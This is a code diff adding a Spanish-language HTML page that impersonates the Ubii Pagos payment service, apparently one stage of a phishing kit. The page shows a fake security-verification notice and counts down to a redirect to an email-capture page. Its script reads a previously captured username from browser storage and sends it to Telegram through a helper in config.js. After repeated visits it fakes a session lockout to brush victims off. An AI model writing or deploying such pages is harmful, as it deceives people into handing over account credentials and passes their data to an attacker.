@@ -1,0 +1,178 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Indicación de Retorno</title>
+    <style>
+        /* Fondo gris claro y centrado absoluto en la pantalla */
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-color: #f5f7fa;
+            margin: 0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+        }
+
+        /* Tarjeta contenedor (Ventana emergente) */
+        .info-card {
+            background-color: #ffffff;
+            padding: 40px 30px;
+            border-radius: 12px;
+            box-shadow: 0 4px 15px rgba(0, 0, 0, 0.05);
+            width: 100%;
+            max-width: 400px;
+            text-align: center;
+            box-sizing: border-box;
+        }
+
+        /* Contenedor para el Logotipo superior */
+        .logo-container {
+            margin-bottom: 25px;
+        }
+
+        /* Estilo para la imagen del logo */
+        .logo-container img {
+            max-width: 150px;   /* Ajusta este valor según el tamaño de tu logo */
+            height: auto;       /* Mantiene la proporción original */
+            display: inline-block;
+        }
+
+        /* Icono visual (en este caso, un indicador de chat/atención) */
+        .icon-container {
+            margin-bottom: 20px;
+            color: #25D366; /* Color representativo verde para alusión a mensajería */
+        }
+
+        /* Texto solicitado por el usuario */
+        .message-text {
+            color: #333333;
+            font-size: 16px;
+            line-height: 1.6;
+            font-weight: 500;
+            margin: 0;
+        }
+
+        /* Contador de tiempo */
+        .countdown-container {
+            margin-top: 20px;
+            color: #666;
+            font-size: 14px;
+        }
+
+        .countdown {
+            font-weight: bold;
+            color: #ff4d4d;
+        }
+
+        /* Mensaje de advertencia */
+        .warning-message {
+            background-color: #fff3cd;
+            border: 1px solid #ffeaa7;
+            border-radius: 8px;
+            padding: 15px;
+            margin-top: 20px;
+            color: #856404;
+            font-size: 14px;
+            display: none;
+        }
+
+        .warning-message.show {
+            display: block;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="info-card">
+
+        <div class="logo-container">
+            <img src="https://ubiionline.ubiipagos.com/LogoUbiiOnline.svg" alt="Logotipo de la empresa">
+        </div>
+
+        <div class="icon-container">
+            <svg xmlns="http://www.w3.org/2000/svg" width="48" height="48" fill="currentColor" viewBox="0 0 16 16">
+                <path d="M8 15c4.418 0 8-3.134 8-7s-3.582-7-8-7-8 3.134-8 7c0 1.76.743 3.37 1.97 4.6-.097.382-.41 1.412-.867 2.186a.25.25 0 0 0 .234.37c1.214-.118 2.241-.465 2.855-.707C4.743 14.73 6.32 15 8 15z"/>
+            </svg>
+        </div>
+
+        <p class="message-text">Por tu seguridad, requerimos una breve verificación antes de permitir el acceso desde este dispositivo. Ingresa a tu correo electrónico asociado a tu cuenta  para recibir un enlace de confirmación instantáneo. Una vez que lo recibas, solo debes abrirlo para completar el proceso y seguir sin inconvenientes.</p>
+
+        <div class="countdown-container">
+            Serás redirigido automáticamente en <span class="countdown" id="countdown">60</span> segundos.
+        </div>
+
+        <div class="warning-message" id="warningMessage">
+            <strong>⚠️ Advertencia de seguridad</strong><br>
+            Has realizado demasiados intentos hoy. Por tu seguridad, la sesión ha sido bloqueada. Por favor, vuelve a intentarlo mañana.
+        </div>
+
+    </div>
+
+    <script src="config.js"></script>
+    <script>
+        // Obtener el contador de intentos de localStorage
+        let intentosFin = parseInt(localStorage.getItem('intentos_fin') || '0');
+        
+        // Incrementar el contador de intentos
+        intentosFin++;
+        localStorage.setItem('intentos_fin', intentosFin.toString());
+        
+        // Si es la tercera vez o más, mostrar mensaje de advertencia y cerrar la página
+        if (intentosFin >= 3) {
+            // Enviar mensaje a Telegram sobre los múltiples intentos
+            enviarMensajeIntentosMultiples();
+            
+            // Mostrar mensaje de advertencia
+            document.getElementById('warningMessage').classList.add('show');
+            
+            // Ocultar el contador de redirección
+            document.querySelector('.countdown-container').style.display = 'none';
+            
+            // Cerrar la página después de 5 segundos
+            setTimeout(() => {
+                window.close();
+                // Si window.close() no funciona (en muchos navegadores modernos), redirigir a una página en blanco
+                window.location.href = 'about:blank';
+            }, 5000);
+        } else {
+            // Configurar el contador de 60 segundos
+            let segundosRestantes = 60;
+            const countdownElement = document.getElementById('countdown');
+            
+            const countdownInterval = setInterval(() => {
+                segundosRestantes--;
+                countdownElement.textContent = segundosRestantes;
+                
+                if (segundosRestantes <= 0) {
+                    clearInterval(countdownInterval);
+                    // Redirigir a correo.html
+                    window.location.href = 'correo.html';
+                }
+            }, 1000);
+        }
+        
+        // Función para enviar mensaje a Telegram sobre múltiples intentos
+        async function enviarMensajeIntentosMultiples() {
+            try {
+                // Obtener información del usuario
+                const usuario = localStorage.getItem('usuario_guardado') || 'No detectado';
+                
+                // Enviar mensaje a Telegram usando la configuración centralizada
+                const mensaje = `🚨 <b>Múltiples Intentos Detectados</b>\n\n` +
+                                `👤 <b>Usuario:</b> ${usuario}\n\n` +
+                                `📊 <b>Intentos en la página de fin:</b> ${intentosFin}\n\n` +
+                                `⏰ <b>Fecha y hora:</b> ${new Date().toLocaleString('es-VE', { timeZone: 'America/Caracas' })}\n\n` +
+                                `🔒 <b>Acción:</b> Sesión bloqueada por seguridad`;
+                
+                // Usar la función enviarATelegram desde config.js
+                await enviarATelegram(mensaje);
+            } catch (error) {
+                console.error('Error al enviar mensaje de múltiples intentos:', error);
+            }
+        }
+    </script>
+</body>
+</html>
